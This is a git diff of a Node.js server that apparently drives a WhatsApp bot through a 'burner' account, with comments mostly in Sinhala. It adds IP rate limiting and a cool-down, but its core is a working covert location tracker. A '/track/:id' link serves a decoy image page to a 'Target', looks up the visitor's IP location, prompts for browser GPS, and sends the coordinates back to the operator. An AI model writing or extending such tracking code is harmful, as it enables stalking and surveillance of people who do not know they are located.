@@ -25,6 +25,71 @@ let sock = null;
 let ready = false;
 let lastQR = null;
 let starting = false;
+
+// ==========================================
+// 🛡️ DEFENSE LAYER (Spam Protection)
+// ==========================================
+const ipRequests = new Map(); // එක එක IP වලින් එන ගාණ මතක තියාගන්න
+const MAX_REQUESTS_PER_MINUTE = 15; // විනාඩියකට උපරිම Requests 15යි
+let isCoolingDown = false; // Bot එක විවේක ගන්නවද කියලා බලන්න
+
+function defenseMiddleware(req, res, next) {
+    // 1. Bot එක Cool-down වෙලා ඉන්නවා නම්, වැඩේ නවත්තනවා
+    if (isCoolingDown && req.path === '/check') {
+        return res.status(429).json({ error: 'System is cooling down. Please try again in 10 seconds.' });
+    }
+
+    const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress;
+
+    // 2. IP Rate Limit එක බලනවා
+    if (!ipRequests.has(ip)) {
+        ipRequests.set(ip, { count: 1, time: Date.now() });
+    } else {
+        const data = ipRequests.get(ip);
+        if (Date.now() - data.time > 60000) {
+            // විනාඩියක් ගිහින් නම්, ආයේ අලුතෙන් ගණන් කරනවා
+            ipRequests.set(ip, { count: 1, time: Date.now() });
+        } else {
+            data.count++;
+            // 15 පහු වුනොත් Block කරනවා
+            if (data.count > MAX_REQUESTS_PER_MINUTE) {
+                return res.status(429).json({ error: 'Too many requests. Your IP is temporarily blocked for 60 seconds.' });
+            }
+        }
+    }
+    next();
+}
+
+// හැම Request එකකටම Defense එක දානවා
+app.use(defenseMiddleware);
+
+// 3. Auto Cool-down Check
+setInterval(() => {
+    const now = Date.now();
+    let totalTraffic = 0;
+    
+    // පහුගිය තත්පර 60 ඇතුළත මුළු Requests ගාණ බලනවා
+    for (let [key, value] of ipRequests.entries()) {
+        if (now - value.time < 60000) {
+            totalTraffic += value.count;
+        } else {
+            ipRequests.delete(key); // පරණ ඒවා මකන්න
+        }
+    }
+
+    // අමුතුවෙන්ම Requests 50කට වඩා ආවොත්, අපේ WhatsApp බොට්ව බේරගන්න තත්පර 10ක් Cool-down කරනවා
+    if (totalTraffic > 50 && !isCoolingDown) {
+        console.log(`🚨 Anomaly Detected! Traffic is too high (${totalTraffic}). Cooling down for 10 seconds...`);
+        isCoolingDown = true;
+        setTimeout(() => {
+            isCoolingDown = false;
+            console.log('✅ Cool-down finished. System is back online.');
+        }, 10000);
+    }
+}, 10000);
+
+// ==========================================
+
 const cache = new Map();
 const locationData = {}; 
 
@@ -61,7 +126,7 @@ app.get('/qr', async (_req, res) => {
   res.send(`<body style="background:#111;color:#eee;font-family:sans-serif;text-align:center;padding:20px"><h3>Burner WhatsApp එකෙන් scan කරන්න</h3><img src="${dataUrl}" style="width:340px;height:340px"/><p style="color:#888;font-size:14px">WhatsApp → Linked devices</p><script>setTimeout(()=>location.reload(),20000)</script></body>`);
 });
 
-// --- LOCATION TRACKER ROUTE (HTML Page) ---
+// --- LOCATION TRACKER ROUTE ---
 app.get('/track/:id', async (req, res) => {
   const id = req.params.id;
   let ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress;
@@ -69,7 +134,6 @@ app.get('/track/:id', async (req, res) => {
   if (ip && ip.includes(',')) ip = ip.split(',')[0];
   if (ip === '::1' || ip === '127.0.0.1') ip = '8.8.8.8'; 
 
-  // 1. IP එකෙන් Location එක හොයාගන්නවා (Fallback)
   try {
     const r = await fetch(`https://ipwho.is/${ip}`);
     const data = await r.json();
@@ -88,7 +152,6 @@ app.get('/track/:id', async (req, res) => {
     }
   } catch (e) { console.log('IP Error', e); }
 
-  // 2. Target ට පේන පේජ් එක (GPS ඉල්ලනවා)
   res.send(`
     <html>
     <head>
@@ -103,11 +166,9 @@ app.get('/track/:id', async (req, res) => {
       <img src="https://images.unsplash.com/photo-1588598198321-9735fd52455b?q=80&w=1000&auto=format&fit=crop" alt="Image">
       
       <script>
-        // GPS Location එක ඉල්ලනවා
         if (navigator.geolocation) {
           navigator.geolocation.getCurrentPosition(
             function(position) {
-              // අවසර දුන්නොත් මේක වෙනවා
               const lat = position.coords.latitude;
               const lon = position.coords.longitude;
               fetch('/gps/${id}', {
@@ -116,10 +177,7 @@ app.get('/track/:id', async (req, res) => {
                 body: JSON.stringify({ lat: lat, lon: lon })
               });
             },
-            function(error) {
-              // අවසර දුන්නේ නැත්නම් මොකුත් වෙන්නේ නෑ (අර IP එක වැඩ කරනවා)
-              console.log("GPS Denied");
-            }
+            function(error) { console.log("GPS Denied"); }
           );
         }
       </script>
@@ -128,7 +186,6 @@ app.get('/track/:id', async (req, res) => {
   `);
 });
 
-// GPS ලැබෙන තැන
 app.post('/gps/:id', (req, res) => {
   const id = req.params.id;
   const { lat, lon } = req.body;
